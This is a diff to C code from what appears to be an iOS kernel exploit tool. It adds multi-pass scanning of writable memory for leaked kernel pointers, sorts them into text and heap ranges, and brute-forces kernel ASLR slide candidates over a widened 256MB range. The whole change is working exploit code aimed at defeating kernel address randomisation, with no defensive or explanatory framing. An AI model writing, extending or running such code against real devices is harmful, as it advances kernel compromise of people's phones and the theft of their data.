@@ -32010,16 +32010,119 @@ static void r560_kaslr_slide_compute(void) {
     }
     rlog("--- Step 2: Pointer classification ---\n");
     rlog("  TEXT-range (0xFFFFFFF0...): %d pointers\n", n_text_range);
-    rlog("  Heap-range (0xFFFFFFE0...): %d pointers\n\n", n_heap_range);
+    rlog("  Heap-range (0xFFFFFFE0...): %d pointers\n", n_heap_range);
+
+    /* Print all TEXT-range pointers for analysis */
+    if (n_text_range > 0) {
+        rlog("  TEXT-range pointer values:\n");
+        for (int i = 0; i < n_kptrs; i++) {
+            if (kptrs[i] >= 0xFFFFFFF000000000ULL)
+                rlog("    0x%llx (page base: 0x%llx)\n", kptrs[i], kptrs[i] & ~0x3FFFULL);
+        }
+    }
+    /* Print sample heap pointers */
+    rlog("  Sample heap-range pointers (first 20):\n");
+    int hcount = 0;
+    for (int i = 0; i < n_kptrs && hcount < 20; i++) {
+        if (kptrs[i] < 0xFFFFFFF000000000ULL) {
+            rlog("    0x%llx\n", kptrs[i]);
+            hcount++;
+        }
+    }
+    rlog("\n");
+
+    /* Step 2b: Multi-pass scanning — run 5 passes to catch more TEXT ptrs */
+    rlog("--- Step 2b: Multi-pass scan (5 passes, 50ms apart) ---\n");
+    for (int pass = 1; pass <= 4; pass++) {
+        usleep(50000); /* 50ms between passes */
+        mach_vm_address_t addr2 = 0;
+        mach_vm_size_t size2 = 0;
+        vm_region_basic_info_data_64_t info2;
+        mach_msg_type_number_t cnt2;
+        mach_port_t obj2 = MACH_PORT_NULL;
+        int added = 0;
+        while (1) {
+            cnt2 = VM_REGION_BASIC_INFO_COUNT_64;
+            kern_return_t kr = mach_vm_region(mach_task_self(), &addr2, &size2,
+                VM_REGION_BASIC_INFO_64, (vm_region_info_t)&info2, &cnt2, &obj2);
+            if (kr != KERN_SUCCESS) break;
+            if ((info2.protection & VM_PROT_WRITE) && size2 <= 0x4000000) {
+                volatile uint64_t *p = (volatile uint64_t *)addr2;
+                uint64_t nqw = size2 / 8;
+                for (uint64_t i = 0; i < nqw && n_kptrs < MAX_KPTRS; i++) {
+                    uint64_t v = p[i];
+                    if (v == 0 || v == ~0ULL) continue;
+                    if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF100000000ULL && (v & 0x3FFF) == 0) {
+                        int dup = 0;
+                        for (int j = 0; j < n_kptrs; j++) {
+                            if (kptrs[j] == v) { dup = 1; break; }
+                        }
+                        if (!dup) { kptrs[n_kptrs++] = v; added++; }
+                    }
+                }
+            }
+            addr2 += size2;
+        }
+        rlog("  Pass %d: +%d new unique pointers (total: %d)\n", pass + 1, added, n_kptrs);
+    }
+    /* Recount TEXT-range after multi-pass */
+    n_text_range = 0; n_heap_range = 0;
+    for (int i = 0; i < n_kptrs; i++) {
+        if (kptrs[i] >= 0xFFFFFFF000000000ULL) n_text_range++;
+        else n_heap_range++;
+    }
+    rlog("  After multi-pass: %d TEXT-range, %d heap-range, %d total\n\n", n_text_range, n_heap_range, n_kptrs);
+    if (n_text_range > 0) {
+        rlog("  All TEXT-range pointers after multi-pass:\n");
+        for (int i = 0; i < n_kptrs; i++) {
+            if (kptrs[i] >= 0xFFFFFFF000000000ULL)
+                rlog("    0x%llx\n", kptrs[i]);
+        }
+    }
+
+    /* Step 2c: Infer segment bases from TEXT pointers directly */
+    rlog("\n--- Step 2c: Infer segment bases from TEXT pointers ---\n");
+    if (n_text_range > 0) {
+        /* Group TEXT pointers by their 2MB-aligned page base */
+        uint64_t groups[32];
+        int n_groups = 0;
+        for (int i = 0; i < n_kptrs; i++) {
+            if (kptrs[i] < 0xFFFFFFF000000000ULL) continue;
+            uint64_t base2m = kptrs[i] & ~0x1FFFFFULL; /* 2MB aligned */
+            int found = 0;
+            for (int g = 0; g < n_groups; g++) {
+                if (groups[g] == base2m) { found = 1; break; }
+            }
+            if (!found && n_groups < 32) groups[n_groups++] = base2m;
+        }
+        rlog("  Unique 2MB-aligned bases from TEXT pointers:\n");
+        for (int g = 0; g < n_groups; g++) {
+            rlog("    0x%llx\n", groups[g]);
+        }
+
+        /* For each TEXT pointer, compute what slide would be needed for each known base */
+        rlog("  Potential slides (ptr - known_base) for each TEXT pointer:\n");
+        for (int i = 0; i < n_kptrs; i++) {
+            if (kptrs[i] < 0xFFFFFFF000000000ULL) continue;
+            for (int b = 0; b < num_bases; b++) {
+                int64_t diff = (int64_t)(kptrs[i] - bases[b]);
+                if (diff >= 0 && diff < 0x10000000LL && (diff & 0x1FFFFF) == 0) {
+                    rlog("    ptr=0x%llx - %s=0x%llx → slide=0x%llx (%lld MB)\n",
+                         kptrs[i], base_names[b], bases[b], (uint64_t)diff, diff / (1024*1024));
+                }
+            }
+        }
+    }
 
     /* Step 3: Try all 2MB-aligned slides from 0 to 64MB against each base */
-    rlog("--- Step 3: Slide candidate search ---\n");
+    rlog("\n--- Step 3: Slide candidate search ---\n");
 
     #define MAX_CANDIDATES 64
     struct { uint64_t slide; int hits; } candidates[MAX_CANDIDATES];
     int n_candidates = 0;
 
-    for (uint64_t slide = 0; slide < 0x4000000ULL; slide += 0x200000) {
+    /* Search up to 256MB (iOS 27 may use larger slide range than classic 64MB) */
+    for (uint64_t slide = 0; slide < 0x10000000ULL; slide += 0x200000) {
         int hits = 0;
         for (int i = 0; i < n_kptrs; i++) {
             uint64_t v = kptrs[i];
